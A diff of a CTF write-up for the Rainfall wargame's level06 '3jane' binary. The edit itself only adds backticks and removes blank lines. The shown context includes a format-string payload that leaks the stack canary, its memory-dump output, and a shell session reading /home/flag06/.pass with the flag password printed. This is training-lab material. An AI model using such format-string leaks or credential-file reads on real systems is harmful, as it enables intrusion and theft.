@@ -89,7 +89,7 @@ It says we can find the value of the canary with a format string vuln, by printi
 level06@rainfall:~$ python3 -c 'import sys; sys.stdout.buffer.write(b"%p "*20)' | ./3jane 
   [VILLA STRAYLIGHT] Access restricted.
   [3JANE] Convince me.
-[3JANE] Request ID: [3JANE] Logging: 0x7fffffffe090 (nil) (nil) (nil) (nil) 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x20702520 0x400000000 0x87236dd5c1251e00 0x7fffffffe2b0 0x401686 0x7fffffffe390 0x87236dd5c1251e00 0x7fffffffe350 
+[3JANE] Request ID: [3JANE] Logging: 0x7fffffffe090 (nil) (nil) (nil) (nil) 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x20702520 0x400000000 `0x87236dd5c1251e00` 0x7fffffffe2b0 0x401686 0x7fffffffe390 0x87236dd5c1251e00 0x7fffffffe350 
 [3JANE] Access code: [3JANE] Access denied.
 ...
 ```
@@ -153,8 +153,6 @@ $ whoami
 flag06
 $ cat /home/flag06/.pass
 c1t0kg9pklac7x4c7sn7iqgfppkz4usq
-$ 
-
 ```
 
 Success !
